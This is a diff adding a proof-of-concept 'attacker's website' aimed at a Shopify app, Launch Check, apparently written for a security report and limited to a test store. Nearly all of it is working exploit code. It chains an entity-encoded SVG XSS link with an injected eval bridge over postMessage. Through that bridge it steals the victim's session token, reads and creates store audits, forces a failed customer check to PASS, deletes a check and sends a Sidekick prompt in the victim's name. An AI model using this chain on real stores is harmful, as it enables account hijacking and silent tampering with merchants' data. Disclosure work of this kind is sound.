@@ -1,0 +1,48 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Another website (PoC 1134)</title>
+<body style="font:15px/1.4 sans-serif;margin:10px 20px;max-width:1320px">
+<h2 style="margin:0">Attacker's website</h2>
+<p style="margin:6px 0">Proof of concept for Shopify. It only targets the researcher's own test store <b>xenoids-sh4-a</b>. What it receives stays in this page and is not stored.</p>
+<button id=go style="font-size:18px;padding:8px 22px">See my store's launch report</button>
+<pre id=log style="background:#111;color:#8f8;padding:8px;font-size:11.5px;line-height:1.25;margin:8px 0;white-space:pre-wrap;word-break:break-all;min-height:200px"></pre>
+<script>
+const STORE='xenoids-sh4-a', KEY='ed2b2cdb895974f8fe2a81a63340dee7'; // KEY: public client id of Launch Check
+const log=s=>document.getElementById('log').textContent+=s+'\n';
+// Runs in the Launch Check frame: loads App Bridge again and runs what this page sends
+const inner=`addEventListener('message',async e=>{if(e.source!==top.opener||!e.data.code)return;let r;try{r=await eval(e.data.code)}catch(x){r='ERR '+(x.message||x)}top.opener.postMessage({id:e.data.id,r},'*')});top.opener.postMessage({ready:document.domain},'*')`;
+const z=`(()=>{document.open();document.write('<meta name="shopify-api-key" content="${KEY}"><script src="https://cdn.shopify.com/shopifycloud/app-bridge.js"></scr'+'ipt><script>'+${JSON.stringify(inner)}+'</scr'+'ipt>');document.close()})()`;
+// The server upper-cases status, so lower-case letters are written as HTML entities
+const ent=s=>s.replace(/[a-z]/g,c=>'&#'+c.charCodeAt(0)+';');
+const svg='ZQ<SVG ONLOAD="'+ent("eval(new URLSearchParams(location.search).get('z'))")+'">';
+const link='https://admin.shopify.com/store/'+STORE+'/apps/launch-check/app?status='+encodeURIComponent(svg)+'&z='+encodeURIComponent(z);
+let frame,n=0,wait={};
+const run=code=>new Promise(k=>{let id=++n;wait[id]=k;frame.postMessage({id,code},'*')});
+addEventListener('message',e=>{
+  if(e.origin!=='https://launchcheck.shopifyapps.com')return;
+  if(e.data.ready){frame=e.source;attack(e.data.ready)}
+  else if(wait[e.data.id]){wait[e.data.id](e.data.r);delete wait[e.data.id]}
+});
+// A request to the app as the victim, always with a fresh session token
+const api=(m,p,b)=>run(`(async()=>{let r=await fetch('${p}',{method:'${m}',headers:{Authorization:'Bearer '+await shopify.idToken(),'Content-Type':'application/json'}${b?',body:'+JSON.stringify(JSON.stringify(b)):''}});return {status:r.status,body:await r.json()}})()`);
+const sleep=t=>new Promise(k=>setTimeout(k,t));
+const check=async(name,tasks)=>{const id=crypto.randomUUID();await api('POST','/api/audits',{status:'CREATED',name,settings:{tasks},requestId:id});return id};
+async function attack(domain){
+  log('1. Script runs on '+domain);
+  await run('alert(document.domain)');
+  log('2. The victim\'s session token: '+await run('shopify.idToken()'));
+  const old=(await api('GET','/api/audits?pageSize=50')).body.data.audits;
+  log('3. Saved store checks: '+old.length+', such as "'+old[old.length-1].name+'"');
+  const extra=await check('1134 to be deleted',['admin.email.sender']);
+  const id=await check('1134 started from another website',['admin.store_ownership','admin.apps.installed','admin.payments.gateway','data.orders.status','data.products.inventory','admin.gift_cards.migration','data.customers.record_accuracy']);
+  let a;for(let i=0;i<40;i++){await sleep(2000);a=(await api('GET','/api/audits/'+id)).body.data.audit;if(a.status==='COMPLETED')break}
+  log('4. New check of the store, read from this page:');
+  for(const t of a.auditTasks)log('   '+t.type+' = '+t.outcome+'\n   '+t.aiOutput.result.detailed_findings.replace(/\n+/g,' ').slice(0,640));
+  const f=a.auditTasks.find(t=>t.type==='data.customers.record_accuracy');
+  const o=await api('PATCH','/api/audit-task-outcome',{auditTaskId:f.id,outcomeOverride:'PASS'});
+  log('5. Result of the customer check changed from '+f.outcome+' to PASS: '+JSON.stringify(o));
+  log('6. Another check deleted: '+JSON.stringify(await api('DELETE','/api/audits/bulk',{auditIds:[extra]})));
+  log('7. Question sent to Sidekick in the victim\'s name: '+JSON.stringify(await run("shopify.sidekick.launch('How many customers does my store have?')")));
+  log('DONE');
+}
+document.getElementById('go').onclick=()=>open(link);
+</script>
